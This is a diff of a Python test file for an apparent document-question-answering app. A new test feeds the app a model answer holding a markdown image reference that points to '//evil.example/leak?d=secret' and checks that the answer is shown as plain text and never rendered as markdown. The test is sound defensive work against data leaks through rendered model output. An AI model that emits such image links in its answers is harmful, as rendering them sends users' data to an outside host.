@@ -40,7 +40,7 @@ def ask(at, text):
 def test_answer_with_citations_and_sources(make_app):
     at = ask(make_app(FakeGenerator(GOOD)), "shared responsibility model security AWS")
     assert not at.exception
-    assert any("shared between AWS" in m.value for m in at.markdown)
+    assert any("shared between AWS" in t.value for t in at.text)
     labels = [e.label for e in at.expander]
     assert any(l.startswith("[S1] Security Doc") and "page 1" in l for l in labels)
     assert [m.label for m in at.metric] == ["Retrieval", "End to end", "Model"]
@@ -57,6 +57,15 @@ def test_fabricated_citation_is_flagged_to_the_user(make_app):
     raw = {**GOOD, "answer": "Shared [S1] and invented [S9].", "used_sources": ["S1", "S9"]}
     at = ask(make_app(FakeGenerator(raw)), "shared responsibility model security AWS")
     assert any("S9" in w.value for w in at.warning)
+
+
+def test_model_output_is_never_rendered_as_markdown(make_app):
+    """Reference-style image + protocol-relative URL slips past regex sanitizing; plain-text rendering is the defense."""
+    payload = "Fact [S1].\n\n![x][r]\n\n[r]: //evil.example/leak?d=secret"
+    at = ask(make_app(FakeGenerator({**GOOD, "answer": payload})), "shared responsibility model security AWS")
+    assert any("evil.example" in t.value for t in at.text)  # shown as inert text
+    assert not any("evil.example" in m.value for m in at.markdown)  # never passed to the markdown renderer
+    assert not any("evil.example" in w.value for w in at.warning)
 
 
 def test_question_is_logged_by_default(make_app, corpus):
